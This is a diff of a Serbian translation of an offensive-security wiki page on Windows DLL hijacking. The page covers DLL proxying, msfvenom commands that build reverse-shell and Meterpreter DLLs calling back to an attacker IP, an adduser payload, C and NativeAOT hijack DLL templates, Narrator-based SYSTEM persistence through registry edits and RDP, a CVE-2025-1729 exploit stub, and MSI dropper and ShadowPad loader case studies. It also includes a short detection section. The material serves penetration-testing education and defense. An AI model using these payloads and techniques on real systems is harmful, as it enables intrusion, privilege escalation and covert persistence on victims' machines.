-[**Winpeas** ](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS) će proveriti da li imate dozvole za pisanje u bilo kojoj fascikli unutar system PATH-a.\
-Ostali zanimljivi automatizovani alati za otkrivanje ove ranjivosti su **PowerSploit functions**: _Find-ProcessDLLHijack_, _Find-PathDLLHijack_ i _Write-HijackDll._
+[**Winpeas** ](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)proveriće da li imate dozvolu za pisanje u bilo kom direktorijumu unutar sistemske putanje PATH.\
+Drugi zanimljivi automatizovani alati za otkrivanje ove ranjivosti su **PowerSploit funkcije**: _Find-ProcessDLLHijack_, _Find-PathDLLHijack_ i _Write-HijackDll._
 
-### Primer
+### <span class="translation-source-anchor" id="example"></span>Primer
 
-Ako pronađete scenario koji se može iskoristiti, jedna od najvažnijih stvari za uspešno iskorišćavanje jeste da **napravite DLL koji exportuje barem sve funkcije koje će izvršna datoteka uvesti iz njega**. Ipak, imajte na umu da je DLL Hijacking koristan za [eskalaciju sa nivoa Medium Integrity na High **(zaobilaženjem UAC-a)**](../../authentication-credentials-uac-and-efs/index.html#uac) ili sa[ **High Integrity na SYSTEM**](../index.html#from-high-integrity-to-system)**.** Primer **kako da napravite ispravan DLL** možete pronaći u ovoj studiji o DLL hijacking-u, usmerenoj na izvršavanje putem DLL hijacking-a: [**https://www.wietzebeukema.nl/blog/hijacking-dlls-in-windows**](https://www.wietzebeukema.nl/blog/hijacking-dlls-in-windows)**.**\
-Pored toga, u **sledećem odeljku** možete pronaći neke **osnovne primere koda za DLL** koji mogu poslužiti kao **šabloni** ili za pravljenje **DLL-a sa exportovanim funkcijama koje nisu neophodne**.
+Ako pronađete scenario koji se može iskoristiti, jedan od najvažnijih uslova za uspešnu eksploataciju jeste da **napravite DLL koji izvozi bar sve funkcije koje će izvršni fajl uvesti iz njega**. Imajte na umu da je DLL Hijacking koristan za [eskalaciju sa nivoa Medium Integrity na High **(zaobilaženjem UAC-a)**](../../authentication-credentials-uac-and-efs/index.html#uac) ili sa[ **High Integrity na SYSTEM**](../index.html#from-high-integrity-to-system)**.** Primer **kako napraviti ispravan DLL** možete pronaći u ovoj analizi DLL hijacking-a usmerenoj na njegovo korišćenje za izvršavanje: [**https://www.wietzebeukema.nl/blog/hijacking-dlls-in-windows**](https://www.wietzebeukema.nl/blog/hijacking-dlls-in-windows)**.**\
+Pored toga, u **narednom odeljk**u možete pronaći nekoliko **osnovnih primera DLL koda** koji mogu poslužiti kao **šabloni** ili za pravljenje **DLL-a koji izvozi funkcije koje nisu potrebne**.
 
-## **Kreiranje i kompajliranje DLL-ova**
+## <span class="translation-source-anchor" id="creating-and-compiling-dlls"></span>**Pravljenje i kompajliranje DLL-ova**
 
-### **DLL Proxifying**
+### <span class="translation-source-anchor" id="dll-proxifying"></span>**Proksiranje DLL-ova**
 
-U suštini, **DLL proxy** je DLL koji može da **izvrši vaš zlonamerni kod kada se učita**, ali i da **izlaže** i **radi** kako se **očekuje**, tako što **prosleđuje sve pozive pravoj biblioteci**.
+U suštini, **DLL proksi** je DLL koji može da **izvrši vaš zlonamerni kod kada se učita**, ali i da **izlaže funkcije** i **radi** kako se **očekuje**, tako što **prosleđuje sve pozive pravoj biblioteci**.
 
-Pomoću alata [**DLLirant**](https://github.com/redteamsocietegenerale/DLLirant) ili [**Spartacus**](https://github.com/Accenture/Spartacus) možete da **navedete izvršnu datoteku i izaberete biblioteku** koju želite da proxify-ujete, pa da **generišete proxified DLL**, ili da **navedete DLL** i **generišete proxified DLL**.
+Pomoću alata [**DLLirant**](https://github.com/redteamsocietegenerale/DLLirant) ili [**Spartacus**](https://github.com/Accenture/Spartacus) možete **navesti izvršni fajl i izabrati biblioteku** koju želite da proksirate, pa **generisati proksirani DLL**, ili **navesti DLL** i **generisati proksirani DLL**.
 
 ### **Meterpreter**
 
-**Get rev shell (x64):**
+**Dobijte reverznu ljusku (x64):**
 
 ```bash
 msfvenom -p windows/x64/shell/reverse_tcp LHOST=192.169.0.100 LPORT=4444 -f dll -o msf.dll
@@ -453,15 +459,15 @@ msfvenom -p windows/x64/shell/reverse_tcp LHOST=192.169.0.100 LPORT=4444 -f dll 
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.169.0.100 LPORT=4444 -f dll -o msf.dll
 ```
 
-**Kreirajte korisnika (x86, nisam video x64 verziju):**
+**Kreirajte korisnika (x86, nisam video verziju za x64):**
 
 ```bash
 msfvenom -p windows/adduser USER=privesc PASS=Attacker@123 -f dll -o msf.dll
 ```
 
-### Sopstveni
+### <span class="translation-source-anchor" id="your-own"></span>Vaša sopstvena
 
-U mnogim slučajevima, DLL koji kompajlirate mora da **eksportuje svaku funkciju koju uvozi victim proces**. Ako nedostaje neki neophodan export, binarni fajl ne može da ga razreši i exploit ne uspeva.
+U mnogim slučajevima, DLL koji kompajlirate mora **da izvozi svaku funkciju koju proces žrtve uvozi**. Ako nedostaje obavezni izvoz, binarna datoteka ne može da ga razreši i eksploatacija ne uspeva.
 
 <details>
 <summary>C šablon za DLL (Win10)</summary>
@@ -504,7 +510,7 @@ BOOL WINAPI DllMain (HANDLE hDll, DWORD dwReason, LPVOID lpReserved){
 ```
 
 <details>
-<summary>C++ DLL primer sa kreiranjem korisnika</summary>
+<summary>Primer C++ DLL-a sa kreiranjem korisnika</summary>
 
 ```c
 //x86_64-w64-mingw32-g++ -c -DBUILDING_EXAMPLE_DLL main.cpp
@@ -559,14 +565,14 @@ BOOL APIENTRY DllMain (HMODULE hModule, DWORD ul_reason_for_call, LPVOID lpReser
 
 </details>
 
-### NativeAOT DLL sa inicijalizacijom pokrenutom izvozom
+### <span class="translation-source-anchor" id="nativeaot-dll-with-export-triggered-initialization"></span>NativeAOT DLL sa inicijalizacijom pokrenutom pozivom izvezene funkcije
 
-Samostalna **.NET NativeAOT deljena biblioteka** može da se koristi kao postavljeni native DLL bez implementacije eksplicitnog `DllMain`. Izvezite statičke C# metode pomoću `[UnmanagedCallersOnly(EntryPoint = "...")]`; kada native host pozove jednu od ovih ulaznih tačaka koje generiše kompajler, NativeAOT inicijalizuje modul, a metoda `[ModuleInitializer]` se izvršava pre tela izvezene C# metode. Za ovaj izlaz nije potrebno posebno instalirati .NET runtime.<sup>[[26]](#references)[[27]](#references)[[28]](#references)[[29]](#references)</sup>
+Samostalna **.NET NativeAOT deljena biblioteka** može se koristiti kao podmetnuti nativni DLL bez implementiranja eksplicitne funkcije `DllMain`. Izvezite statičke C# metode pomoću `[UnmanagedCallersOnly(EntryPoint = "...")]`; kada nativni host pozove jednu od tih ulaznih tačaka koje je generisao kompajler, NativeAOT inicijalizuje modul, a metoda `[ModuleInitializer]` izvršava se pre tela izvezene C# metode. Za rad dobijene datoteke nije potrebno da .NET runtime bude zasebno instaliran.<sup>[[26]](#references)[[27]](#references)[[28]](#references)[[29]](#references)</sup>
 
-DLL-u su i dalje potrebni **nazivi izvoza i potpisi kompatibilni sa ABI-jem** koje izabrani host zaista poziva. Minimalni stubovi mogu biti dovoljni da pokrenu inicijalizaciju, ali nedostajući izvozi mogu da spreče učitavanje, a neispravan potpis može da ošteti poziv. Ispitajte importe hosta i proverite rezultat pomoću `dumpbin /exports payload.dll` pre nego što preimenujete izlaznu datoteku u naziv zavisnosti koji host očekuje.<sup>[[26]](#references)[[28]](#references)</sup>
+DLL i dalje mora da sadrži **nazive izvezenih funkcija i potpise kompatibilne sa ABI-jem** koje izabrani host zaista poziva. Minimalne implementacije mogu biti dovoljne da pokrenu inicijalizaciju, ali nedostajuće izvezene funkcije mogu sprečiti učitavanje, a pogrešan potpis može narušiti ispravnost poziva. Popišite funkcije koje host uvozi i proverite rezultat pomoću `dumpbin /exports payload.dll` pre nego što izlaznoj datoteci date naziv zavisnosti koji host očekuje.<sup>[[26]](#references)[[28]](#references)</sup>
 
 <details>
-<summary>Minimalni izvezeni NativeAOT DLL</summary>
+<summary>Minimalni NativeAOT DLL sa izvezenim funkcijama</summary>
 
 ```csharp
 using System;
@@ -593,7 +599,7 @@ public static class Exports
 
 </details>
 
-Konfigurišite projekat kao samostalnu nativnu deljenu biblioteku za Windows:<sup>[[26]](#references)[[27]](#references)</sup>
+Konfigurišite projekat kao samostalnu nativnu Windows deljenu biblioteku:<sup>[[26]](#references)[[27]](#references)</sup>
 
 ```xml
 <PropertyGroup>
@@ -611,35 +617,35 @@ dumpbin /exports .\bin\Release\net7.0\win-x64\publish\SideloadPoc.dll
 Copy-Item .\bin\Release\net7.0\win-x64\publish\SideloadPoc.dll .\<expected-name>.dll
 ```
 
-Postavite preimenovani DLL pored kopirane ranjive izvršne datoteke i pokrenite host kroz putanju koda koja poziva kompatibilni export. Ovaj pristup s inicijalizatorom izbegava smeštanje složene logike direktno u `DllMain`, ali preduslovi za sideloading ostaju isti: loader mora da razreši zavisnost po imenu, izabere direktorijum aplikacije i da je prethodno ne pronađe preko KnownDLLs, već učitanog modula, SxS redirekcije ili ograničenih zastavica `LOAD_LIBRARY_SEARCH_*`.<sup>[[26]](#references)[[30]](#references)</sup>
+Postavite preimenovani DLL pored kopiranog, ranjivog izvršnog fajla i pokrenite host putem putanje izvršavanja koja poziva kompatibilni export. Ovaj pristup sa inicijalizatorom izbegava obavljanje složenih operacija direktno u `DllMain`, ali preduslovi za sideload ostaju nepromenjeni: loader mora da razreši zavisnost po imenu, izabere direktorijum aplikacije i ne sme prethodno da je razreši putem KnownDLLs, već učitanog modula, SxS preusmeravanja ili restriktivnih `LOAD_LIBRARY_SEARCH_*` zastavica.<sup>[[26]](#references)[[30]](#references)</sup>
 
-Za uobičajene native predloške pogledajte [Windows C payloads](../windows-c-payloads.md). Prva faza učitana putem sideloading-a može naknadno da izvrši [process hollowing](../../../reversing/common-api-used-in-malware.md#process-hollowing-aka-runpe), ali to je zasebna tehnika ubacivanja, a ne deo razrešavanja DLL-a.
+Za uobičajene izvorne šablone pogledajte [Windows C payload-e](../windows-c-payloads.md). Prva faza učitana putem sideload-a može zatim da izvede [process hollowing](../../../reversing/common-api-used-in-malware.md#process-hollowing-aka-runpe), ali to je zasebna tehnika ubrizgavanja, a ne deo razrešavanja DLL-a.
 
-## Detekcija: učitavanja biblioteka pomoću DLL masquerading-a
+## <span class="translation-source-anchor" id="detection-dll-masquerading-library-loads"></span>Detekcija: učitavanje biblioteka uz maskiranje DLL-ova
 
-Elastic Defend 9.5.0 obogaćuje događaj učitavanja biblioteke vrednošću `dll.Ext.defense_evasions: "DLL Hijack: Masquerading"` kada učitana datoteka nije potpisana od strane Microsofta, a njen naziv se poklapa sa nazivom iz keširanog inventara Windows/sistemskih DLL-ova u Elastic-u. Time se analiza inventara naziva datoteka, sistemskih lokacija i potpisa premešta u senzor krajnje tačke; osnovni EQL zato može da se svede na:<sup>[[26]](#references)</sup>
+Elastic Defend 9.5.0 dopunjuje događaj učitavanja biblioteke poljem `dll.Ext.defense_evasions: "DLL Hijack: Masquerading"` kada učitani fajl nije potpisan Microsoft potpisom, a njegovo ime se poklapa sa imenom iz Elastic-ovog keširanog inventara Windows/sistemskih DLL-ova. Time se analiza inventara imena fajlova, sistemske lokacije i potpisa premešta u senzor na krajnjem uređaju; osnovni EQL se zato može svesti na:<sup>[[26]](#references)</sup>
 
 ```text
 library where host.os.type == "windows" and event.action == "load" and
   dll.Ext.defense_evasions : "DLL Hijack: Masquerading"
 ```
 
-Tretirajte obogaćivanje kao vredan pivot, a ne kao dokaz samo po sebi. Povećajte nivo pouzdanosti kada potpisani host učitava DLL iz sopstvenog **direktorijuma u koji korisnik može da upisuje**, DLL nije potpisan ili mu se ne veruje, a `dll.Ext.relative_file_creation_time` pokazuje da je kreiran neposredno pre učitavanja. Izuzimanja ograničite na tačnu kombinaciju izdavača, host procesa i putanje instalacije; nemojte globalno potiskivati podudaranje naziva DLL-a jer legitimni instaleri i aplikacije mogu da isporučuju privatne biblioteke sa nazivima sličnim sistemskim.<sup>[[26]](#references)</sup>
+Tretirajte obogaćivanje podataka kao važan trag za dalju istragu, a ne kao dokaz samo po sebi. Pouzdanost procene raste kada potpisani host proces učitava DLL iz sopstvenog direktorijuma **u koji korisnik može da upisuje**, kada DLL nema potpis ili mu se ne veruje i kada `dll.Ext.relative_file_creation_time` pokazuje da je napravljen neposredno pre učitavanja. Ograničite izuzetke na tačnu kombinaciju izdavača, host procesa i instalacione putanje; nemojte globalno isključivati detekciju za naziv DLL-a koji se poklapa s drugim nazivom, jer legitimni instalacioni programi i aplikacije mogu da isporučuju sopstvene biblioteke čiji nazivi liče na sistemske.<sup>[[26]](#references)</sup>
 
-Na senzorima bez tog obogaćivanja, ponašanje približno odredite korelacijom podudarnog naziva DLL-a sa putanjom učitavanja koja nije sistemska, odsustvom Microsoft potpisa ili nepouzdanim Microsoft potpisom i kratkim intervalom između kreiranja fajla i učitavanja. Za to je potreban ažuriran inventar naziva DLL-ova i uska izuzimanja za `%SystemRoot%\\System32`, `SysWOW64`, `WinSxS` i druge odobrene putanje za isporuku.<sup>[[26]](#references)</sup>
+Na senzorima bez tog obogaćivanja, približno otkrijte isto ponašanje povezivanjem naziva DLL-a koji se poklapa s drugim nazivom, putanje učitavanja van sistemskih direktorijuma, nepostojećeg ili nepouzdanog Microsoft potpisa i kratkog intervala između kreiranja datoteke i učitavanja. Za to su potrebni ažuran inventar naziva DLL-ova i usko definisani izuzeci za `%SystemRoot%\\System32`, `SysWOW64`, `WinSxS` i druge odobrene putanje za instalaciju.<sup>[[26]](#references)</sup>
 
-## Studija slučaja: DLL Hijack lokalizacione DLL biblioteke Narrator OneCore TTS (pristupačnost/ATs)
+## <span class="translation-source-anchor" id="case-study-narrator-onecore-tts-localization-dll-hijack-accessibilityats"></span>Studija slučaja: preuzimanje OneCore TTS lokalizacionog DLL-a koji koristi Narrator (pristupačnost/ATs)
 
-Windows Narrator.exe i dalje pri pokretanju proverava predvidljivu lokalizacionu DLL biblioteku specifičnu za jezik, koju je moguće hijackovati radi proizvoljnog izvršavanja koda i održavanja prisustva.<sup>[[7]](#references)</sup>
+Windows Narrator.exe pri pokretanju i dalje traži predvidljiv lokalizacioni DLL specifičan za jezik, što se može zloupotrebiti za proizvoljno izvršavanje koda i održavanje pristupa.<sup>[[7]](#references)</sup>
 
 Ključne činjenice
-- Putanja provere (aktuelne verzije): `%windir%\System32\speech_onecore\engines\tts\msttsloc_onecoreenus.dll` (EN-US).
-- Nasleđena putanja (starije verzije): `%windir%\System32\speech\engine\tts\msttslocenus.dll`.
-- Ako na putanji OneCore postoji DLL kojim upravlja napadač i u koji može da upisuje, on se učitava i izvršava se `DllMain(DLL_PROCESS_ATTACH)`. Nisu potrebni izvozi.
+- Putanja koju program proverava (aktuelne verzije): `%windir%\System32\speech_onecore\engines\tts\msttsloc_onecoreenus.dll` (EN-US).
+- Ranija putanja (starije verzije): `%windir%\System32\speech\engine\tts\msttslocenus.dll`.
+- Ako se na OneCore putanji nalazi DLL koji napadač kontroliše i u koji može da upisuje, DLL se učitava i `DllMain(DLL_PROCESS_ATTACH)` se izvršava. Nisu potrebni exporti.
 
-Pronalaženje pomoću Procmon-a
+Otkrivanje pomoću Procmon-a
 - Filter: `Process Name is Narrator.exe` i `Operation is Load Image` ili `CreateFile`.
-- Pokrenite Narrator i posmatrajte pokušaj učitavanja navedene putanje.
+- Pokrenite Narrator i posmatrajte pokušaj učitavanja sa navedene putanje.
 
 Minimalni DLL
 ```c
@@ -655,39 +661,39 @@ BOOL WINAPI DllMain(HINSTANCE h, DWORD r, LPVOID) {
 ```
 
 OPSEC tišina
-- Naivni hijack će aktivirati glasovni izlaz/istaknuti UI. Da biste ostali neprimetni, pri priključivanju izlistajte Narrator niti, otvorite glavnu nit (`OpenThread(THREAD_SUSPEND_RESUME)`) i suspendujte je pomoću `SuspendThread`; nastavite u svojoj niti. Pogledajte PoC za kompletan kod.<sup>[[8]](#references)</sup>
+- Naivan hijack će proizvesti zvuk ili istaći elemente korisničkog interfejsa. Da biste ostali neprimetni, pri učitavanju nabrojte Narrator niti, otvorite glavnu nit (`OpenThread(THREAD_SUSPEND_RESUME)`) i primenite `SuspendThread` na nju; nastavite rad u sopstvenoj niti. Kompletan kod pogledajte u PoC-u.<sup>[[8]](#references)</sup>
 
-Pokretanje i postojanost putem Accessibility konfiguracije
-- Kontekst korisnika (HKCU): `reg add "HKCU\Software\Microsoft\Windows NT\CurrentVersion\Accessibility" /v configuration /t REG_SZ /d "Narrator" /f`
+Pokretanje i trajnost putem konfiguracije pristupačnosti
+- Korisnički kontekst (HKCU): `reg add "HKCU\Software\Microsoft\Windows NT\CurrentVersion\Accessibility" /v configuration /t REG_SZ /d "Narrator" /f`
 - Winlogon/SYSTEM (HKLM): `reg add "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Accessibility" /v configuration /t REG_SZ /d "Narrator" /f`
-- Uz navedeno, pokretanje Narrator-a učitava podmetnuti DLL. Na bezbednoj radnoj površini (ekranu za prijavljivanje) pritisnite CTRL+WIN+ENTER da biste pokrenuli Narrator; vaš DLL se izvršava kao SYSTEM na bezbednoj radnoj površini.
+- Uz navedenu konfiguraciju, pokretanje Narrator-a učitava podmetnuti DLL. Na bezbednoj radnoj površini (ekranu za prijavljivanje), pritisnite CTRL+WIN+ENTER da pokrenete Narrator; vaš DLL se izvršava kao SYSTEM na bezbednoj radnoj površini.
 
-Izvršavanje SYSTEM procesa pokrenuto putem RDP-a (lateralno kretanje)
+Izvršavanje kao SYSTEM pokrenuto putem RDP-a (bočno kretanje)
 - Dozvolite klasični RDP bezbednosni sloj: `reg add "HKLM\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp" /v SecurityLayer /t REG_DWORD /d 0 /f`
-- Povežite se sa hostom putem RDP-a, a na ekranu za prijavljivanje pritisnite CTRL+WIN+ENTER da biste pokrenuli Narrator; vaš DLL se izvršava kao SYSTEM na bezbednoj radnoj površini.
-- Izvršavanje se zaustavlja kada se RDP sesija zatvori — odmah izvršite inject/migrate.
+- Povežite se sa hostom putem RDP-a i na ekranu za prijavljivanje pritisnite CTRL+WIN+ENTER da pokrenete Narrator; vaš DLL se izvršava kao SYSTEM na bezbednoj radnoj površini.
+- Izvršavanje se zaustavlja kada se RDP sesija zatvori — odmah obavite injektovanje ili migraciju.
 
-Bring Your Own Accessibility (BYOA)
-- Možete klonirati ugrađeni unos registra Accessibility Tool (AT) (npr. CursorIndicator), izmeniti ga tako da pokazuje na proizvoljni binarni fajl/DLL, uvesti ga, a zatim postaviti `configuration` na ime tog AT-a. Time se proizvoljno izvršavanje posreduje kroz Accessibility framework.
+Donesite sopstveni alat za pristupačnost (BYOA)
+- Možete klonirati unos u registru za ugrađeni alat za pristupačnost (AT), npr. CursorIndicator, izmeniti ga tako da pokazuje na proizvoljnu binarnu datoteku ili DLL, uvesti ga, a zatim podesiti `configuration` na ime tog AT-a. Time se proizvoljno izvršavanje obavlja posredstvom okvira za pristupačnost.
 
 Napomene
 - Upisivanje u `%windir%\System32` i menjanje HKLM vrednosti zahtevaju administratorska prava.
-- Celokupna logika payload-a može da se nalazi u `DLL_PROCESS_ATTACH`; izvozi nisu potrebni.
+- Celokupna logika payload-a može se nalaziti u `DLL_PROCESS_ATTACH`; eksportovane funkcije nisu potrebne.
 
-## Studija slučaja: CVE-2025-1729 - Eskalacija privilegija pomoću TPQMAssistant.exe
+## <span class="translation-source-anchor" id="case-study-cve-2025-1729---privilege-escalation-using-tpqmassistantexe"></span>Studija slučaja: CVE-2025-1729 - Eskalacija privilegija pomoću TPQMAssistant.exe
 
-Ovaj slučaj prikazuje **Phantom DLL Hijacking** u Lenovo TrackPoint Quick Menu-u (`TPQMAssistant.exe`), evidentiran kao **CVE-2025-1729**.<sup>[[2]](#references)[[3]](#references)</sup>
+Ovaj slučaj prikazuje **Phantom DLL Hijacking** u Lenovo TrackPoint Quick Menu (`TPQMAssistant.exe`), evidentiran kao **CVE-2025-1729**.<sup>[[2]](#references)[[3]](#references)</sup>
 
-### Detalji ranjivosti
+### <span class="translation-source-anchor" id="vulnerability-details"></span>Detalji ranjivosti
 
-- **Komponenta**: `TPQMAssistant.exe`, smešten u `C:\ProgramData\Lenovo\TPQM\Assistant\`.
-- **Planirani zadatak**: `Lenovo\TrackPointQuickMenu\Schedule\ActivationDailyScheduleTask` pokreće se svakog dana u 9:30 u kontekstu prijavljenog korisnika.
-- **Dozvole direktorijuma**: Omogućeno je pisanje za `CREATOR OWNER`, pa lokalni korisnici mogu da smeste proizvoljne fajlove.
-- **Ponašanje DLL pretrage**: Prvo pokušava da učita `hostfxr.dll` iz svog radnog direktorijuma i beleži „NAME NOT FOUND“ ako fajl nedostaje, što ukazuje na prioritet pretrage u lokalnom direktorijumu.
+- **Komponenta**: `TPQMAssistant.exe` nalazi se na lokaciji `C:\ProgramData\Lenovo\TPQM\Assistant\`.
+- **Zakazani zadatak**: `Lenovo\TrackPointQuickMenu\Schedule\ActivationDailyScheduleTask` pokreće se svakog dana u 9:30 u kontekstu prijavljenog korisnika.
+- **Dozvole direktorijuma**: Korisnici iz grupe `CREATOR OWNER` mogu da upisuju u direktorijum, što lokalnim korisnicima omogućava da u njega smeste proizvoljne datoteke.
+- **Ponašanje pri pretraživanju DLL-ova**: Prvo pokušava da učita `hostfxr.dll` iz svog radnog direktorijuma i beleži „NAME NOT FOUND“ ako datoteka nedostaje, što ukazuje na to da pretraga lokalnog direktorijuma ima prednost.
 
-### Implementacija exploita
+### <span class="translation-source-anchor" id="exploit-implementation"></span>Implementacija eksploatacije
 
-Napadač može da smesti zlonamerni `hostfxr.dll` stub u isti direktorijum i iskoristi nedostajući DLL za izvršavanje koda u kontekstu korisnika:
+Napadač može da smesti zlonamerni `hostfxr.dll` stub u isti direktorijum i iskoristi DLL koji nedostaje da bi postigao izvršavanje koda u kontekstu korisnika:
 
 ```c
 #include <windows.h>
@@ -701,27 +707,27 @@ BOOL APIENTRY DllMain(HMODULE hModule, DWORD fdwReason, LPVOID lpReserved) {
 }
 ```
 
-### Tok napada
+### <span class="translation-source-anchor" id="attack-flow"></span>Tok napada
 
-1. Kao standardni korisnik, postavite `hostfxr.dll` u `C:\ProgramData\Lenovo\TPQM\Assistant\`.
+1. Kao standardni korisnik, smestite `hostfxr.dll` u `C:\ProgramData\Lenovo\TPQM\Assistant\`.
 2. Sačekajte da se zakazani zadatak pokrene u 9:30 u kontekstu trenutnog korisnika.
 3. Ako je administrator prijavljen kada se zadatak izvrši, zlonamerni DLL se pokreće u administratorskoj sesiji sa srednjim nivoom integriteta.
-4. Povežite standardne UAC bypass tehnike da biste podigli privilegije sa srednjeg nivoa integriteta na SYSTEM.
+4. Povežite standardne tehnike zaobilaženja UAC-a da biste prešli sa srednjeg nivoa integriteta na SYSTEM privilegije.
 
-## Studija slučaja: MSI CustomAction dropper + DLL side-loading preko potpisanog host procesa (wsc_proxy.exe)
+## <span class="translation-source-anchor" id="case-study-msi-customaction-dropper--dll-side-loading-via-signed-host-wsc_proxyexe"></span>Studija slučaja: MSI dropper sa CustomAction + DLL side-loading preko potpisanog host procesa (wsc_proxy.exe)
 
-Akteri pretnji često kombinuju dropper-e zasnovane na MSI-ju sa DLL side-loading-om kako bi izvršili payload-e u okviru pouzdanog, potpisanog procesa.<sup>[[10]](#references)</sup>
+Akteri pretnji često kombinuju dropper-e zasnovane na MSI-ju sa DLL side-loading tehnikom kako bi izvršili payload-e u okviru pouzdanog, potpisanog procesa.<sup>[[10]](#references)</sup>
 
 Pregled lanca
-- Korisnik preuzima MSI. CustomAction se neprimetno pokreće tokom GUI instalacije (npr. LaunchApplication ili VBScript akcija) i rekonstruiše sledeću fazu iz ugrađenih resursa.
-- Dropper upisuje legitimni, potpisani EXE i zlonamerni DLL u isti direktorijum (primer para: wsc_proxy.exe potpisan od strane Avast-a + wsc.dll pod kontrolom napadača).
-- Kada se pokrene potpisani EXE, Windows redosledom pretrage DLL-ova prvo učitava wsc.dll iz radnog direktorijuma, izvršavajući kod napadača u okviru potpisanog roditeljskog procesa (ATT&CK T1574.001).
+- Korisnik preuzima MSI. CustomAction se neprimetno pokreće tokom instalacije preko GUI-ja (npr. LaunchApplication ili VBScript akcija) i rekonstruiše sledeću fazu iz ugrađenih resursa.
+- Dropper upisuje legitimnu, potpisanu EXE datoteku i zlonamerni DLL u isti direktorijum (primer para: wsc_proxy.exe koji je potpisao Avast + wsc.dll pod kontrolom napadača).
+- Kada se potpisana EXE datoteka pokrene, Windows redosled pretrage DLL-ova najpre učitava wsc.dll iz radnog direktorijuma, čime se izvršava napadačev kod u okviru potpisanog procesa (ATT&CK T1574.001).
 
 Analiza MSI-ja (šta tražiti)
 - Tabela CustomAction:
-  - Potražite stavke koje pokreću izvršne datoteke ili VBScript. Primer sumnjivog obrasca: LaunchApplication pokreće ugrađenu datoteku u pozadini.
-  - U Orca (Microsoft Orca.exe) pregledajte tabele CustomAction, InstallExecuteSequence i Binary.
-- Ugrađeni/rascepkani payload-i u MSI CAB-u:
+  - Potražite unose koji pokreću izvršne datoteke ili VBScript. Primer sumnjivog obrasca: LaunchApplication u pozadini izvršava ugrađenu datoteku.
+  - U programu Orca (Microsoft Orca.exe) pregledajte tabele CustomAction, InstallExecuteSequence i Binary.
+- Ugrađeni/podeljeni payload-i u MSI CAB-u:
   - Administrativno izdvajanje: msiexec /a package.msi /qb TARGETDIR=C:\out
   - Ili koristite lessmsi: lessmsi x package.msi C:\out
   - Potražite više malih fragmenata koje VBScript CustomAction spaja i dešifruje. Uobičajen tok:
@@ -734,10 +740,10 @@ Analiza MSI-ja (šta tražiti)
 ' 4) Write reconstructed PE(s) to disk (e.g., wsc_proxy.exe and wsc.dll)
 ```
 
-Praktično sideloading pomoću wsc_proxy.exe
-- Smestite ove dve datoteke u isti folder:
+Praktični sideloading pomoću wsc_proxy.exe
+- Smestite ove dve datoteke u istu fasciklu:
   - wsc_proxy.exe: legitimni potpisani host (Avast). Proces pokušava da učita wsc.dll po imenu iz svog direktorijuma.
-  - wsc.dll: DLL napadača. Ako nisu potrebni posebni exports, DllMain može biti dovoljan; u suprotnom, napravite proxy DLL i prosledite potrebne exports pravoj biblioteci, dok payload pokrećete u DllMain.
+  - wsc.dll: napadačev DLL. Ako nisu potrebni određeni eksporti, DllMain može biti dovoljan; u suprotnom, napravite proxy DLL i prosledite potrebne eksporte originalnoj biblioteci, dok se payload izvršava u DllMain.
 - Napravite minimalni DLL payload:
 
 ```c
@@ -751,145 +757,144 @@ BOOL WINAPI DllMain(HINSTANCE h, DWORD r, LPVOID) {
 }
 ```
 
-- Za zahteve za eksportima koristite proxying framework (npr. DLLirant/Spartacus) da biste generisali forwarding DLL koji takođe izvršava vaš payload.
+- Za zahteve u vezi sa eksportima, koristite okvir za prosleđivanje poziva (npr. DLLirant/Spartacus) da generišete DLL koji prosleđuje pozive i istovremeno izvršava vaš payload.
 
-- Ova tehnika se oslanja na razrešavanje imena DLL-a od strane host binarnog fajla. Ako host koristi apsolutne putanje ili bezbedne zastavice za učitavanje (npr. LOAD_LIBRARY_SEARCH_SYSTEM32/SetDefaultDllDirectories), hijack možda neće uspeti.
-- KnownDLLs, SxS i prosleđeni eksporti mogu uticati na prioritet, pa ih treba uzeti u obzir pri izboru host binarnog fajla i skupa eksportova.
+- Ova tehnika se oslanja na razrešavanje imena DLL-a u programu domaćinu. Ako domaćin koristi apsolutne putanje ili bezbedne opcije učitavanja (npr. LOAD_LIBRARY_SEARCH_SYSTEM32/SetDefaultDllDirectories), preotimanje može da ne uspe.
+- KnownDLLs, SxS i prosleđeni eksporti mogu da utiču na redosled pretrage i moraju se uzeti u obzir pri izboru programa domaćina i skupa eksporta.
 
-## Potpisani trojci + šifrovani payload-i (studija slučaja ShadowPad)
+## <span class="translation-source-anchor" id="signed-triads--encrypted-payloads-shadowpad-case-study"></span>Potpisane trijade + šifrovani payloadi (studija slučaja ShadowPad)
 
-Check Point je opisao kako Ink Dragon postavlja ShadowPad pomoću **trojca od tri fajla** koji se stapa s legitimnim softverom, dok osnovni payload ostaje šifrovan na disku:<sup>[[12]](#references)</sup>
+Check Point je opisao kako Ink Dragon postavlja ShadowPad pomoću **trijade od tri datoteke** da bi se uklopio u legitiman softver, dok glavni payload ostaje šifrovan na disku:<sup>[[12]](#references)</sup>
 
-1. **Potpisani host EXE** – zloupotrebljavaju se proizvođači kao što su AMD, Realtek ili NVIDIA (`vncutil64.exe`, `ApplicationLogs.exe`, `msedge_proxyLog.exe`). Napadači preimenuju izvršnu datoteku tako da liči na Windows binarnu datoteku (na primer, `conhost.exe`), ali Authenticode potpis ostaje važeći.
-2. **Zlonamerni loader DLL** – postavlja se pored EXE-a pod očekivanim imenom (`vncutil64loc.dll`, `atiadlxy.dll`, `msedge_proxyLogLOC.dll`). DLL je obično MFC binarna datoteka obfuskirana pomoću ScatterBrain framework-a; njen jedini zadatak je da pronađe šifrovani blob, dešifruje ga i reflektivno mapira ShadowPad.
-3. **Šifrovani payload blob** – često se čuva kao `<name>.tmp` u istom direktorijumu. Nakon mapiranja dešifrovanog payload-a u memoriju, loader briše TMP fajl kako bi uništio forenzičke dokaze.
+1. **Potpisani EXE domaćina** – zloupotrebljavaju se programi proizvođača kao što su AMD, Realtek ili NVIDIA (`vncutil64.exe`, `ApplicationLogs.exe`, `msedge_proxyLog.exe`). Napadači preimenuju izvršnu datoteku tako da izgleda kao Windows binarna datoteka (na primer `conhost.exe`), ali Authenticode potpis ostaje važeći.
